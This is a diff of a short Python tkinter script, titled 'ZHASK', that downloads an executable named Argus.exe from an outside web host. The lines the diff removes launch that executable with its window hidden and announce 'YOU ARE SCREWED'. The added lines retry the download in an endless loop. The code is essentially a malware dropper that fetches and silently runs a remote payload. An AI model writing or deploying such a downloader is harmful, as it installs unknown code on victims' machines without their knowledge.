@@ -1,12 +1,28 @@
 import os
 import shutil
 import subprocess
+import time
 import urllib.request
 from pathlib import Path
 import tkinter as tk
 from tkinter import messagebox
 
 URL = "https://darkglitch.vercel.app/argus/Argus.exe"
+
+def download_argus(destination):
+    while True:
+        try:
+            messagebox.showinfo("ZHASK", "TRY DOWNLOADING ARGUS")
+            urllib.request.urlretrieve(URL, destination)
+
+            if destination.exists() and destination.stat().st_size > 0:
+                messagebox.showwarning("ZHASK", "DOWNLOAD COMPLETED")
+                return True
+        except Exception as e:
+            messagebox.showerror("ZHASK", "DOWNLOAD FAILED")
+        messagebox.showwarning("ZHASK", "RETRYING 3S...")
+        time.sleep(3)
+
 
 def main():
     root = tk.Tk()
@@ -17,17 +33,10 @@ def main():
 
     destination_exe = argus_dir / "Argus.exe"
 
-    try:
-        urllib.request.urlretrieve(URL, destination_exe)
-        if destination_exe.exists():
-            messagebox.showwarning("ZHASK", "YOU ARE SCREWED")
-            subprocess.Popen([str(destination_exe)], creationflags=subprocess.CREATE_NO_WINDOW)
-        else:
-            messagebox.showwarning("ZHASK", "YOU ARE NOT SCREWED")
-    except Exception as e:
-        messagebox.showerror("ZHASK", "YOU ARE NOT SCREWED")
+    download_argus(destination_exe)
 
-    messagebox.showwarning(f"Copied to: {destination_exe}")
+
+    messagebox.showwarning("ZHASK", f"{destination_exe}")
 
 if __name__ == "__main__":
     main()
